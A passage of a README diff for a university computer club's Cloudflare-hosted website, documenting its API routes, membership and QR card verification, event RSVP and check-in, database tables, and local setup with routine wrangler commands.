+| GET | `/api/verify/photo/<token>` | public | Member photo, **only while the card is ACTIVE** |
+| GET | `/api/public/highlights` · `/api/public/committee` · `/api/public/events[/<slug>]` | public | Website content |
+| GET | `/api/files/<key>` | public (except `members/**`) | R2 file proxy |
+| POST | `/api/admin/login` · `/api/admin/logout` | — | Session start/end (login rate-limited; sets/clears the session + sign-in marker cookies) |
+| GET | `/api/admin/me` · POST `/api/admin/change-password` | admin | Account |
+| GET | `/api/admin/config` | admin | Frontend config (e.g. Google client ID presence) |
+| POST | `/api/admin/google` | public | "Sign in with Google" token exchange |
+| GET/POST/PATCH/DELETE | `/api/admin/users[/:id]` | super admin | Manage admin accounts |
+| GET/POST/PATCH/DELETE | `/api/admin/committee[/:id]` + `/photo` + `/idphoto` | admin | Committee CRUD (website photo + 4:3 ID-card cut-out upload/delete) |
+| POST | `/api/admin/verify-password` | admin | Password confirmation for restricted actions (rate-limited, audited) |
+| GET/POST/PATCH/DELETE | `/api/admin/highlights[/:id]` + `/image` | admin | Highlights CRUD |
+| GET/POST/PATCH/DELETE | `/api/admin/events[/:id]` + `/banner\|/image\|/resource\|/gallery` | admin | Events CRUD |
+| GET | `/api/admin/membership` · `/export` | admin | List / CSV export |
+| POST | `/api/admin/membership/bulk` | admin | Bulk-add a previous member (multipart: name, program, NDUB ID, batch, photo) |
+| PATCH/DELETE | `/api/admin/membership/:id` | admin | Approve / reject / edit / delete, **mark fee paid/unpaid** (`action: payment`) |
+| GET | `/api/admin/stats` | admin | Dashboard analytics — status/fee counts, 6-month application trend, RSVP booked vs checked-in |
+| GET | `/api/admin/rsvp-summary` | admin | Per-event RSVP summary (booked / walk-ins / checked-in) for the Event Check-in page |
+| GET | `/api/admin/events/<id>/rsvps` · `/rsvps/export` | admin | Registered list + stats / **CSV attendance export** |
+| POST | `/api/admin/events/<id>/checkin` | admin | Door scan — verifies card QR (or manual Club ID) inside the scan window, admits / refuses |
+| POST/GET | `/api/events/<slug>/rsvp` | public | Book a spot (Club ID + NDUB email) / check my booking status |
+| GET | `/api/admin/membership/:id/idcard` | admin | ID-card data + verification URL |
+| POST | `/api/admin/membership/:id/verification` | admin | `revoke` / `restore` / `replace` |
+| GET/PATCH/DELETE | `/api/admin/messages[/:id]` | admin | Contact inbox |
+| POST | `/api/admin/heartbeat` | admin | Presence heartbeat — refreshes `last_seen_at` for the Admin Users online badges |
+| GET | `/api/admin/security-log` | super admin | Security audit trail (latest 200 events, salted-IP hashes) |
+| DELETE | `/api/admin/security-log` | super admin | Clear the whole log (password-confirmed, audited) |
+| POST | `/api/admin/activate` | public | **"New Admin?"** first-time password claim for freshly created accounts (only while no password exists; race-safe; signs straight in) |
+| POST | `/api/admin/forgot-password` · `/api/admin/reset-password` | public | Password reset — request a 6-digit OTP by email (2-min validity, stored hashed, single use, resend-throttled) then verify it + set the new password |
+| GET/PUT/DELETE | `/api/admin/events/:id/questions[/<qid>]` | admin | Per-event registration questions (short / long / multi) |
+| GET | `/api/events/<slug>/rsvp/questions` | public | The questions a booking form must render |
+| POST | `/api/admin/events/:id/rsvps/:rid/pay` · `/reject` · `/refund` | admin / exec | Confirm payment, cancel a registration, confirm a refund (executives must send `confirm_password`) |
+| GET/PUT | `/api/admin/email/status` · `/templates/<eventId>` · `/preview` | admin / super admin | Email connection health, per-event confirm/reject templates + preview |
+| GET | `/api/admin/email/google/start` · `/callback` · POST `/disconnect` · `/test-send` · `/resend` | super admin | Connect the club Gmail (OAuth, refresh token encrypted in D1), test and resend mails |
+| GET | `/api/admin/certificate/events[/<id>/participants]` | admin | RSVP-enabled events + eligible participants (from check-in data) |
+| POST/GET/DELETE | `/api/admin/certificate/events/:id/template[/config]` | admin | Certificate design upload, name-layer config, delete (password-confirmed) |
+| POST | `/api/admin/certificate/events/:id/generate` · `/certificates/:id/upload` | admin | Register a generated certificate + upload its PDF to R2 |
+| GET/DELETE | `/api/admin/certificate/certificates/:id/pdf` · DELETE `…/:id` · `…/events/:id/certificates` | admin | Download / delete one or all certificates of an event |
+| POST | `/api/admin/certificate/certificates/:id/send` · `/events/:id/send-all` | admin | Email certificates (single or bulk) + per-row send status |
+| GET | `/api/admin/certificate/fonts` · `/fontcss` · `/fontfile` | admin | Google Fonts search + SSRF-whitelisted font proxy (TTF bytes for pdf-lib embedding) |
+| GET | `/api/admin/cleanup/preview` · `/log` · POST `/api/admin/cleanup/run` | super admin | Graduated-member cleanup: eligibility preview, audit log, run one batch (rate-limited) |
+| GET | `/api/push/public-key` | public | VAPID public key for Web Push |
+| GET | `/api/admin/push/status` | admin | Push config state + active subscription count |
+| POST | `/api/admin/push/subscribe` · `/unsubscribe` · `/test` | admin | Enable/disable/test notifications for the signed-in admin's devices |
+
+-----
+
+## 👤 Usage for Members
+
+### 1. Become a member
+
+1. Open the website and click **Join Now** (or go to `/joinnow.html`).
+2. Fill in the form — name, **NDUB student email**, student ID, program,
+   admission semester (e.g. `Fall-22`), batch (e.g. `CSE-22`), contacts,
+   interests. As you type the semester, a live hint shows its month range
+   and your exact membership expiry (31 December of admission year + 4).
+3. Upload the **registration PDF**, **PP photo** and **signature**.
+4. Submit — the site pre-generates your **Club ID** (`CC…`) which becomes your
+   R2 folder and membership ID. Your application starts as **Pending**.
+5. Once the committee approves you, your Club ID is confirmed and your ID card
+   can be produced. Collect the printed card from the club office.
+
+### 2. Verify a membership card (anyone with a phone)
+
+1. Point any camera at the **QR on the back** of the card.
+2. Open the link — it always points to the official
+   `https://ndubcc.pages.dev/verify/<token>` page.
+3. Read the result:
+
+| Screen | Meaning |
+|---|---|
+| ✅ **VERIFIED MEMBER** (green) | Card authentic and currently active |
+| ⚠️ **MEMBERSHIP EXPIRED** (orange) | Record exists but the validity date has passed |
+| ⛔ **CARD REVOKED** (red) | Club revoked this card — do not accept it |
+| ⛔ **CARD REPLACED** (red) | A replacement card was issued; this one is dead |
+| ❌ **INVALID** (red) | QR matches no NDUBCC record |
+
+   Valid cards show photo, name, NDUB ID, Club ID, program and *Valid Until* —
+   never contact details or documents.
+
+### 3. Membership validity
+
+Validity is tied to your **admission year** (typed on the join form as part of
+the admission semester, e.g. `Fall-22`): your 4 academic years start in that
+year, so the membership ALWAYS expires on **31 December of (admission year + 4)**.
+The semester part (Spring/Fall) does not change the expiry:
+
+| Admission semester | Academic years | Valid until |
+|---|---|---|
+| Fall-22 | 2022 – 2026 | **31 Dec 2026** |
+| Spring-26 | 2026 – 2030 | **31 Dec 2030** |
+
+### 4. If your card is lost / expires
+
+- Report the loss immediately to the Moderator's Office — the admin
+  **revokes** the QR (it stops verifying instantly) and can issue a
+  **replacement** with a new QR.
+- After expiry, renew with the club; the admin restores your card or issues a
+  replacement.
+
+### 5. Get in touch
+
+Use the **Contact** page (`/contact.html`) — messages land in the club's admin
+inbox and are answered by the committee.
+
+-----
+
+## 🛠️ Usage for Admin & Club Committee
+
+**Login:** `https://ndubcc.pages.dev/admin/login.html` (or just
+[`/admin/`](https://ndubcc.pages.dev/admin/), which routes by sign-in state)
+with an NDUB domain mail + password, **"Sign in with Google"**, the
+**"New Admin?"** first-time password setup, or **"Forgot password?"** (a
+6-digit OTP is emailed to your NDUB mailbox, valid 2 minutes). Dashboard
+entry: `/admin/dashboard.html`. After logging out, admins land on the login
+page and pressing **Back** returns to the public website — never into a
+signed-out dashboard: a signed-out visitor is bounced to the login page
+**before the dashboard can paint** (fresh visits, Back-button restores and
+bfcache resumes alike), and `/admin` never shows the dashboard without an
+account.
+
+**On a phone:** the sidebar is a drawer — tap the hamburger, or **swipe right**
+to open it and **swipe left** to close it. Every page also offers a one-tap
+**guided tour** the first time you visit it (and anytime from the **?** button
+in the topbar).
+
+### Daily workflow
+
+1. **Membership** (`/admin/membership.html`) — open the **Pending** tab, 🔍 to
+   review details and uploaded files, then **Approve** (auto-assigns Club ID)
+   or **Reject**.
+2. **ID Cards** (`/admin/bulk-idcard.html`) — the single ID-card workspace:
+   load an approved member; the card preview renders automatically (front:
+   photo/name/program/IDs; back: **verification QR**, generated for you).
+   Frame the photo (drag + zoom, **Save** — framing edits are also cached in
+   the browser session and auto-saved on print), then **Print Selected** →
+   *Save as PDF* (CR80: 85.6 × 54 mm, page 1 = front, page 2 = back,
+   centered on 90 × 60 mm). Tick several members to print many cards in one
+   go — one PDF per member. **Reprints reuse the same QR** — only *Issue
+   Replacement* (Membership page) rotates it.
+
+   **🔔 New-application alerts:** click the bell in the topbar (or the
+   *Browser Notifications* card on the dashboard) → *Enable Notifications*
+   → allow the browser prompt. Repeat on every device/admin browser you
+   want alerted; a test button sends a sample notification. Disable from
+   the same places.
+   
+   **Add previous (pre-website) members** via **Add Member** (name, program,
+   NDUB ID, batch, photo): each is stored as an approved member with an
+   auto-generated Club ID.
+3. **Verification control** (Membership page, Card/Verification column) —
+   see status badge, *Valid until*, last-verified time and scan count;
+   actions: 📱 view public verification, ⛔ **Revoke**, ↩️ **Restore**,
+   🔁 **Issue Replacement** (modal shows the new QR to print).
+4. **Events** (`/admin/events.html`) — create the event (overview text,
+   banner, speaker, **venue**, category, status), upload the resources PDF and
+   gallery photos. The event is immediately live at `/events/<slug>` and gets
+   an Event ID like `NDUBCC-EVT-0001`. For seat-limited events open
+   **RSVP settings** (capacity, booking deadline, door scanning window,
+   walk-in approval, optional **payment** with member/non-member fees) — see
+   [`docs/06-Event-RSVP-Guide.md`](docs/06-Event-RSVP-Guide.md).
+5. **Event day — door check-in** (`/admin/checkin.html`) — pick the event,
+   watch the registered table / download the CSV, then tap the floating
+   **scanner button**: scan each member's card QR (or type a Club ID — or a
+   **guest's Student ID / email / name**), approve/refuse walk-ins,
+   **tick payments off with one click**, duplicates are blocked
+   automatically — the live feed counts everyone in. When the event is over,
+   mark it **completed** and the public **participant count fills itself**
+   from the door check-ins.
+6. **Highlights** (`/admin/highlights.html`) — write markdown posts; enable
+   *show in popup* to surface the post on the homepage.
+7. **Committee** (`/admin/committee.html`) — maintain the executive committee
+   list with photos and social links; ordering is controlled with sort order.
+   Set each member's **Student ID** so the card generator can match their
+   membership row (automatic QR + Club ID). Upload the **4:3 ID-card photo** —
+   with **Auto remove background** on (default) any clear photo is turned into
+   a transparent person cut-out **in your browser** before upload; turn it off
+   for photos that are already transparent cut-outs.
+8. **Messages** (`/admin/messages.html`) — triage the contact-form inbox (the
+   weekly graduated-member cleanup also reports here as **system messages**).
+9. **Certificates** (`/admin/certificate.html`) — after the event: pick it,
+   upload the design PDF, drag the name onto it, save, select the participants
+   and **Generate**; then download or **email** the PDFs.
+10. **Admin Users** (`/admin/users.html`) — *super admin only*: create admins
+    with **Name, NDUB email and Role** — there is **no password field**. The
+    system emails the new admin a branded **welcome mail** with the login
+    link; they set their own password via **"New Admin?"** on the login page
+    (or simply sign in with Google). You can also deactivate or delete
+    accounts (delete is password-confirmed).
+
+### Card lifecycle
+
+```
+Application approved
+        ▼
+  Generate ID card ──► printed QR ACTIVE until 31 Dec of
+        │               (admission year + 4)
+        ├─ card lost ──► Revoke ─► Issue Replacement ─► new QR active, old QR dead
+        ├─ misuse ────► Revoke (Restore later if needed)
+        └─ countdown ends ─► EXPIRED ─► renew ─► Restore / Replacement
+```
+
+Full step-by-step guide with screenshots-level detail:
+[`docs/04-IDCard-Generator.md`](docs/04-IDCard-Generator.md).
+
+-----
+
+## 🛡️ QR Membership Verification
+
+Every generated ID card carries a **secure verification QR** on the back.
+Scanning it opens `https://ndubcc.pages.dev/verify/<token>`, a public page that
+checks the card **server-side** against D1.
+
+- Tokens are cryptographically secure (`vfy_` + 100-bit base32,
+  `crypto.getRandomValues`), stored **hashed (SHA-256)** — and AES-GCM
+  encrypted at rest when the `IDCARD_SECRET` secret is configured
+- Membership validity is fixed to the member's **admission year** (join
+  form): 4 academic years — the expiry is ALWAYS **31 December of
+  (admission year + 4)**, e.g. a Fall-22 admit is valid until 31 Dec 2026
+  and a Spring-26 admit until 31 Dec 2030
+- One credential per issued card, **reused on reprints**; a new token is only
+  created via *Issue Replacement*
+- States decided by the database: `ACTIVE` / `EXPIRED` / `REVOKED` /
+  `REPLACED` / `INVALID` — managed from **Admin → Membership** (revoke /
+  restore / replace, scan counters, validity dates)
+- Public page exposes only name, NDUB ID, membership ID, program, photo,
+  status and validity — never contact details, application files or internal IDs
+- The member's **Club ID is printed directly under the QR** on every card back
+  (membership and committee cards), so the ID stays readable even without scanning
+- Member photos on the verification page are served through a token-scoped
+  public endpoint (`/api/verify/photo/<token>`), only while the card is `ACTIVE`
+
+Key pieces: `functions/api/[[path]].js` (`/api/verify/*`, verification admin
+actions) · `verify.html` · `functions/_middleware.js` (`/verify/<token>` route)
+· `migrations/2026-09-21-membership-verifications.sql` · `schema.sql`
+(`membership_verifications`)
+
+Required env vars (`wrangler.toml [vars]` + secret):
+
+- `PUBLIC_BASE_URL` = `https://ndubcc.pages.dev` — base for QR links
+- `IDCARD_VALID_YEARS` = `4` — membership lifetime in years: with a parsed
+  admission semester the expiry is ALWAYS 31 December of (admission year + 4);
+  without one it is counted from the issue date
+- `IDCARD_SECRET` — **secret**, set via
+  `npx wrangler pages secret put IDCARD_SECRET --project-name ndubcc`
+
+-----
+
+## 🎟️ Event RSVP & Door Check-in
+
+Events can require **RSVP** (*"Répondez s'il vous plaît"* — "please respond"):
+members **reserve a seat in advance**, so the club knows the headcount before
+the event, enforces the room **capacity**, and checks everyone in with a
+**QR scan** at the door instead of a paper sheet.
+
+- **Setup** — Admin → Events → *RSVP settings*: capacity, booking deadline, the
+  **door scanning window** (the scanner only works inside it — Bangladesh
+  time) and optional **walk-in approval**; the event editor also takes the
+  **Venue** (shown on cards & the event page)
+- **Booking (two forms)** — the modal first asks **"Are you a club member?"**:
+  - **Club member** → Club ID + NDUB email (validated against approved
+    membership, member data snapshotted)
+  - **Non-member (guest)** → Full Name + **Student ID** + email (any domain) +
+    program (default *B.Sc. in CSE*) + batch + contact — stored in the same
+    registered list with a `guest` badge; the **Student ID becomes their
+    searchable ID** at the door
+- **Payment (optional, per event)** — enable bKash/Nagad channels, the
+  send-money number and member / non-member fees; the booking form shows the
+  number with a **copy button**, takes the **TrxID** for online payments and
+  offers **Cash on spot**; admins **tick payments off with one click**
+  (password-free, audit-logged) — the footer shows **confirmed-only
+  collection totals** (bKash · Nagad · Cash · Total) and the CSV carries a
+  collection summary
+- **Door** — `/admin/checkin.html` (or the floating QR button on any admin
+  page): camera QR scanner (native BarcodeDetector + jsQR fallback),
+  walk-in **Admit now / Refuse** popup, duplicate blocking, registered list
+  with **Batch column**, and a **manual fallback that takes a member Club ID
+  _or_ a guest's Student ID / email / full name** (ambiguous names show a
+  chooser), live check-in feed with capacity counter
+- **After** — registered list + **CSV attendance export** (Excel-friendly
+  UTF-8 BOM; guest rows read "Guest" + Student ID + full contact info);
+  *Delete RSVP data* purges an event's bookings/attendance without touching
+  the event itself; marking the event **completed auto-fills** the public
+  **participant count** from the door check-ins
+- Every decision (card validity, scan window, capacity, duplicates,
+  walk-ins, payment totals) is made **server-side** — the same Pages
+  Function + D1 stack; check-in records feed future **participation
+  certificates**
+
+Full concept explanation + step-by-step walkthrough:
+[`docs/06-Event-RSVP-Guide.md`](docs/06-Event-RSVP-Guide.md).
+
+-----
+
+## 📂 Project Structure
+
+```
+Computer-Club/
+├── index.html              # Home page (+ highlight popup)
+├── about.html              # About the club
+├── committee.html          # Executive committee (from D1)
+├── events.html             # Events listing (from D1)
+├── event.html              # Dynamic event detail (rendered for /events/<slug>)
+├── highlights.html         # Highlights/posts page
+├── gallery.html etc.       # pages/  — gallery, activities, past committees
+├── joinnow.html            # Membership registration form (NDUB mail only)
+├── registration.html       # Printable registration form
+├── contact.html            # Contact form
+├── verify.html             # Public QR verification page (any /verify/<token>)
+├── 404.html                # Error page
+├── offline.html            # Branded offline fallback (service worker)
+├── sw.js                   # Service worker — PWA install, offline caching, push
+├── _headers                # Security headers (CSP, HSTS, …) + cache rules
+├── robots.txt · sitemap.xml# SEO (SEC-019)
+│
+├── assets/
+│   ├── css/                # bootstrap.min.css, style.css
+│   ├── js/
+│   │   ├── main.js         # shared UI (loads header/footer, sliders)
+│   │   ├── public.js       # homepage/committee/events renderers + share
+│   │   ├── event-render.js # unified event page renderer (D1 + static pages)
+│   │   └── gallery-manifest.js  # auto-generated album manifest
+│   ├── img/                # logos, member & event photos
+│   ├── header.html         # shared header include
+│   └── footer.html         # shared footer include
+│
+├── programs/               # Static program/event pages
+│   ├── fest/cse-fest-26/   # CSE FEST 2026 (Fest-Starting, IUPC, STEM
+│   │                       #  Olympiad, Photography, eFootball, NFS…)
+│   ├── activity/           # Competitive Programming Class, Crack The Code
+│   ├── picnic/             # Annual Picnic 2025
+│   └── seminar/            # Seminar pages (CWF, CEP, Cyber Security…)
+│
+├── admin/                  # Admin dashboard (static pages)
+│   ├── index.html          # /admin/ entry — routes by sign-in state (login ↔ dashboard)
+│   ├── login.html          # NDUB-mail login + Google sign-in + "Forgot password?"
+│   │                       #  OTP + "New Admin?" first-time password setup
+│   ├── admin-sw.js         # Admin service worker (scope /admin/) — offline caching,
+│   │                       #  push + notification-click handlers
+│   ├── assets/
+│   │   ├── admin.js        # shared admin JS (API helper, pre-render auth gate +
+│   │   │                   #  bfcache session guard, modals, floating QR launcher,
+│   │   │                   #  NDUBTour tour, drawer swipe gestures, themes/skins, push bell)
+│   │   ├── admin-pwa.js    # admin PWA install popup (once per user) + SW registration
+│   │   ├── admin-manifest.json  # admin app manifest (splash, quick-access shortcuts, icons)
+│   │   └── splash-icon-*.png    # transparent splash icons (no box around the logo)
+│   ├── dashboard.html      # Dashboard home (analytics charts + stats toggle)
+│   ├── committee.html      # Committee manager
+│   ├── highlights.html     # Highlights manager
+│   ├── events.html         # Events manager (+ RSVP settings, registered list, CSV)
+│   ├── checkin.html        # Event Check-in — event list, registered table, CSV, QR scanner + live feed
+│   ├── membership.html     # Applications + verification controls + CSV
+│   ├── bulk-idcard.html    # ID-card workspace (single + bulk print, QR, framing)
+│   ├── certificate.html    # Certificate Generator shell
+│   ├── certificate/        # Certificate editor/generator (pdf-lib, pdf.js, fonts)
+│   ├── messages.html       # Contact inbox
+│   ├── users.html          # Admin users (super admin) — presence + security log
+│   ├── themes.html         # Theme picker (29 skins, personal per browser)
+│   ├── themes/             # One CSS file per theme (incl. clublogo.css, ndublogo.css)
+│   └── account.html        # Own password change + Email Settings (super admin)
+│
+├── workers/cleanup-worker/ # Weekly cron Worker — graduated-member cleanup
+│                           #  (copies functions/lib/cleanup.js via build.sh)
+│
+│
+├── functions/              # Cloudflare Pages Functions (the backend)
+│   ├── _middleware.js      # pretty URLs (/events/<slug>, /verify/<token>), no-cache
+│   ├── lib/webpush.js      # RFC 8291 Web Push payload encryption (VAPID)
+│   ├── lib/gmail.js        # Gmail API sender, templates, HTML sanitizer, D1 logging
+│   ├── lib/qr.js           # QR matrix renderer (→ PNG data URL for emails)
+│   ├── lib/cleanup.js      # shared graduated-member cleanup service (Pages + cron)
+│   └── api/[[path]].js     # catch-all API router (auth, content, files, verify)
+│
+├── schema.sql              # Full D1 schema (all tables)
+├── seed-admins.sql         # Reference: how the first admin accounts are created
+├── seed-committee-12.sql   # Optional committee seed data
+├── migrations/             # Incremental D1 migrations (run with wrangler)
+│   ├── 2026-09-17-contact-messages.sql
+│   ├── 2026-09-18-mother-name-to-program.sql
+│   ├── 2026-09-19-event-code.sql
+│   ├── 2026-09-19-photo-framing.sql
+│   ├── 2026-09-21-admin-google-photo.sql
+│   ├── 2026-09-21-membership-payment.sql
+│   ├── 2026-09-21-membership-verifications.sql
+│   ├── 2026-09-23-membership-batch.sql
+│   ├── 2026-09-23-push-subscriptions.sql
+│   ├── 2026-09-25-admin-last-seen.sql
+│   ├── 2026-09-25-security-log.sql
+│   ├── 2026-09-26-event-rsvps.sql
+│   ├── 2026-09-26-executive-role.sql
+│   ├── 2026-09-27-event-payment.sql
+│   ├── 2026-09-28-event-venue.sql
+│   ├── 2026-09-28-guest-form.sql
+│   ├── 2026-09-29-nagad-number.sql
+│   ├── 2026-09-30-email-system.sql
+│   ├── 2026-09-30-graduated-cleanup.sql
+│   ├── 2026-10-01-certificate-generator.sql
+│   ├── 2026-10-01-remove-email-log-panel.sql
+│   ├── 2026-10-02-certificate-mail-status.sql
+│   ├── 2026-10-02-event-questions.sql
+│   └── 2026-10-06-admin-passwordless.sql   # forgot-password OTP columns + passwordless activation
+├── docs/02-Public-Pages.md       # Public pages + admin personalization
+├── docs/03-Membership System.md   # Membership, Club IDs and verification
+├── docs/04-IDCard-Generator.md   # ID-card & verification user guide
+├── docs/06-Event-RSVP-Guide.md   # RSVP concept + door check-in guide
+├── docs/07-Certificate Generator.md # Certificate generator
+├── docs/09-EMAIL_SYSTEM.md       # Automated Gmail email system
+├── docs/10-NDUBCC_Gmail_API_Google_OAuth_Setup.md # Gmail API OAuth setup
+├── docs/11-Graduated-Member-Cleanup.md # Graduated-member cleanup
+├── docs/12-ONBOARDING_TOUR.md    # Admin onboarding tour
+├── docs/08-APP_CONFIG_GUIDE.md   # app_config + Gmail OAuth
+├── docs/13-Domain-Setup.md       # Custom-domain setup
+├── docs/14-SEO-Guide.md       # SEO playbook (Search Console setup, keywords)
+├── docs/SECURITY-AUDIT-COMBINED.md # Combined security audit and remediation log
+├── docs/screenshots/       # Guide screenshots (public pages, membership, RSVP, email)
+├── highlights/advertisement.js  # Legacy/static highlight data
+├── scripts/               # One-off Node scripts — gallery manifest, VAPID key
+│   │                      #  generator, email previews
+├── tests/                 # Unit-style tests (email modules, cleanup eligibility,
+                           #  joinnow limits/upload flow, certificate API, drawer
+                           #  gestures). Kept OUT of Computer-Club/ so they are not
+                           #  deployed to Cloudflare Pages; run with
+                           #  `node tests/<name>.mjs` from the repo root
+├── wrangler.toml           # D1 + R2 bindings, [vars]
+└── Templates/              # Old HTML templates kept for reference
+```
+
+-----
+
+## 🛠️ Tech Stack
+
+| Layer | Technology |
+|---|---|
+| Frontend | HTML5, CSS3, **Bootstrap 5**, custom `style.css`, Google Fonts (Orbitron/Nunito/Poppins) |
+| UI JS | jQuery 3.4.1, Owl Carousel, WOW.js, Waypoints, Chart.js 4 (dashboard analytics), vanilla-JS renderers (`public.js`, `event-render.js`), PDF.js + pdf-lib + @pdf-lib/fontkit (certificate generator, vendored in `admin/certificate/vendor/`) |
+| Backend | **Cloudflare Pages Functions** (serverless, single catch-all router, no framework) |
+| Database | **Cloudflare D1** (SQLite) — users, sessions, content, membership, verifications |
+| Storage | **Cloudflare R2** object storage — media bucket `ndubcc-media` (member files, event media, committee/highlight images, certificate templates + generated PDFs) |
+| Security | Web Crypto API (SHA-256, AES-GCM), HttpOnly session cookies, NDUB-email restrictions, R2 access control, form bot-trap |
+| Hosting | **Cloudflare Pages** — static assets + functions + edge middleware, plus one companion **Cron Worker** (`workers/cleanup-worker/`) for the weekly graduated-member cleanup |
+| PWA | Service Workers — `sw.js` (public site: offline shell, stale-while-revalidate, Web Push) **and `admin/admin-sw.js`** (admin panel: offline caching + push handlers); Web App Manifests (`site.webmanifest` + `admin/assets/admin-manifest.json`) |
+| Tooling | Wrangler CLI (`d1`, `r2`, `pages`, `deploy` for the cleanup Worker), Node.js scripts (gallery manifest, email previews, unit-style tests for the email/cleanup/certificate logic) |
+
+No package.json / runtime dependencies — everything runs on the Cloudflare edge.
+
+-----
+
+## 🗄️ Database Structure
+
+**Cloudflare D1** (SQLite). Full definition: [`schema.sql`](Computer-Club/schema.sql).
+
+| Table | Purpose |
+|---|---|
+| `users` | Admin accounts — email, salted password hash (`s1$salt$hash`; **NULL for freshly created accounts until the owner sets their own password via "New Admin?"**), name, role (`super_admin` / `admin` / `executive`), is_active, Google profile (`photo_url`, `google_sub`, `google_linked_at`), **forgot-password OTP columns** (`reset_otp_hash` SHA-256, `reset_otp_expires_at`, `reset_otp_requested_at` resend throttle, `reset_otp_attempts`), presence (`last_seen_at`) and audit columns |
+| `sessions` | Login sessions — random token (PK), user, created/expires (7 days) |
+| `committee_members` | Executive committee — committee number, name, designation, department, batch, R2 photo key, social links, sort order |
+| `highlights` | Posts — title, summary, markdown body, R2 image, external link, show-in-popup & published flags |
+| `events` | Events — slug (URL), public Event Code (`NDUBCC-EVT-0001`), title, category, status, date, banner/image/resource R2 keys, overview, speaker info, **venue**, **auto participant count** (filled from door check-ins on completion) |
+| `event_gallery` | Per-event photo gallery — R2 image key, caption, sort order |
+| `event_rsvps` | Event seat bookings — event, member snapshot (club ID, email, program…) **or a guest row** (`is_guest=1`, **Student ID** in the club_id column + name/email/program/batch/contact), payment submission (`pay_channel`, `pay_txn`, `pay_fee`, `pay_confirmed`/by/at), **refund flow** (`refund_status` due/refunded + requested/confirmed timestamps and the confirming admin), status (`confirmed/cancelled/walkin`), source; one booking per member (or guest email) per event; RSVP + payment settings (capacity, deadline, **scan window**, member & non-member fees, **per-channel send-money numbers**) live on `events` |
+| `event_questions` | Per-event **registration questions** — position, type (`short`/`long`/`multi`), label, options (one per line), required flag; cascade-deleted with the event |
+| `event_rsvp_answers` | One row per answered question per booking (`UNIQUE(question_id, rsvp_id)`) — powers the check-in table columns and the attendance CSV; cascade-deleted with the booking or the question |
+| `event_checkins` | Append-only door attendance — event, RSVP, club ID, verified-card reference, method (`qr/manual`), scanning admin, timestamp |
+| `membership` | Applications — Club ID (`CC…`, unique), NDUB email, personal data, admission semester, batch, R2 keys (form/photo/signature), ID-card photo framing, offline fee status (`unpaid/paid` + timestamp + marking admin), status (pending/approved/rejected), review audit, **graduated-cleanup columns** (`graduation_year` inferred at approval, `cleanup_protected`, `cleanup_marked_at`, `cleanup_eligible_at`, `cleanup_skipped`) |
+| `membership_verifications` | One row per issued card credential — SHA-256 token hash (unique), AES-GCM encrypted raw token, status (active/revoked/replaced), issued/valid-until dates, scan counter, timestamps |
+| `contact_messages` | Contact form inbox — name, email, subject, message, read flag |
+| `push_subscriptions` | Admin Web Push endpoints — admin, endpoint (unique), p256dh/auth keys, user agent, active flag, `session_token_hash` (SHA-256 of the login that subscribed); one row per browser **and login**, deleted when that device signs out, so new-application & new-contact alerts never outlive the session that enabled them |
+| `security_log` | Security audit trail — timestamp, event (`login_ok`, `login_fail`, `rate_limited`, `admin_forbidden`, …), salted IP hash, path, detail (super-admin view, latest 200) |
+| `rate_limits` | Fixed-window brute-force counters — key (e.g. `login:<ip>`, `sensconfirm:<id>`), count, window start |
+| `app_config` | Server-side key/value settings — AES-GCM encrypted Gmail refresh token, short-lived OAuth state nonce, password-reset session tokens (no plaintext secrets) — see [`docs/08-APP_CONFIG_GUIDE.md`](docs/08-APP_CONFIG_GUIDE.md) |
+| `event_email_templates` | Per-event email content — confirm + reject (subject, HTML, plain text) with `{{variable}}` placeholders; deleted with the event's RSVP purge |
+| `email_log` | One row per email attempt — type (`membership_confirm`/`event_confirm`/`event_reject`/`event_refund`), record reference, recipient, status, Gmail message ID, safe error, attempts; powers the dedup guards + status badges and self-prunes after 90 days |
+| `certificate_templates` | One row per event (`UNIQUE(event_id)`) — template name, R2 key, page size, orientation and the `field_config_json` name-layer config (position in PDF points, font, size, colour, alignment, rotation, letter-spacing, auto-fit) |
+| `certificates` | One row per generated certificate — event, RSVP, recipient name, R2 key, status (`generating`/`ready`/`failed`) + **mail status** (`sending`/`sent`/`failed`, sent-at, sent-by, error) |
+| `cleanup_log` | One audit row per graduated-member cleanup attempt — trigger (`auto`/`manual`), phase (`dry_run`/`completed`/`failed`/`partial`), reason, graduation year, D1/R2 counts, attempted keys, pending keys, error |
+
+**R2 bucket layout** (`MEDIA` binding):
+
+```
+members/<CLUB-ID>/form.pdf · photo.<ext> · signature.<ext>   ← admin-only via API
+                                     (bulk-added members: photo only)
+events/<slug>/banner.* · image.* · resources.pdf · gallery/*
+committee/<...>.<ext>
+highlights/<...>.<ext>
+certificates/templates/<event-id>/certificate-template.pdf
+certificates/generated/<event-id>/<Name>-c<cert-id>.pdf
+```
+
+-----
+
+## 💻 Local Deployment
+
+Prerequisites: **Node.js 18+** and a (free) Cloudflare account.
+
+```bash
+# 1. Install Wrangler
+npm install -g wrangler        # or use: npx wrangler ...
+
+# 2. Log in to Cloudflare
+npx wrangler login
+
+# 3. Create the D1 database and R2 bucket (first time only)
+npx wrangler d1 create ndubcc-db       # copy the printed database_id into wrangler.toml
+npx wrangler r2 bucket create ndubcc-media
+
+# 4. Create the local database tables
+npx wrangler d1 execute ndubcc-db --local --file=schema.sql
+
+# 5. (Optional) local secrets for encrypted QR tokens + Web Push
+#    (run `node scripts/generate-vapid-keys.js` to get the VAPID values)
+echo "IDCARD_SECRET=some-long-random-string" > .dev.vars
+echo "VAPID_PUBLIC_KEY=<from generator>"   >> .dev.vars
+echo "VAPID_PRIVATE_KEY=<from generator>" >> .dev.vars
+echo "VAPID_SUBJECT=mailto:admin@ndub.edu.bd" >> .dev.vars
+
+# 6. Run the site + API locally
+npx wrangler pages dev .            # → http://localhost:8788
+```
+
+Create the first admin locally (hash format: `s1$<salt>$<sha256(salt + ':' + password)>`,
+see `seed-admins.sql`):
+
+```bash
+npx wrangler d1 execute ndubcc-db --local --command "INSERT OR IGNORE INTO users \
+  (email, password_hash, name, role, created_by) VALUES \
+  ('superadmin@ndub.edu.bd','s1$<salt>$<hash>','NDUBCC Super Admin','super_admin','system')"
+```
+
+Then open `http://localhost:8788` (public site) and
+`http://localhost:8788/admin/login.html` (dashboard).
+
+-----
+
+## 🚀 Production Deployment
+
+The site is hosted on **Cloudflare Pages** (project `ndubcc`, custom domain
+`ndubcc.pages.dev`). Two ways to deploy:
+
+### Option A — Git integration (recommended)
+
+Any push to `main` is built and deployed automatically by Cloudflare Pages —
+no extra commands. Static assets and `functions/` are picked up from the
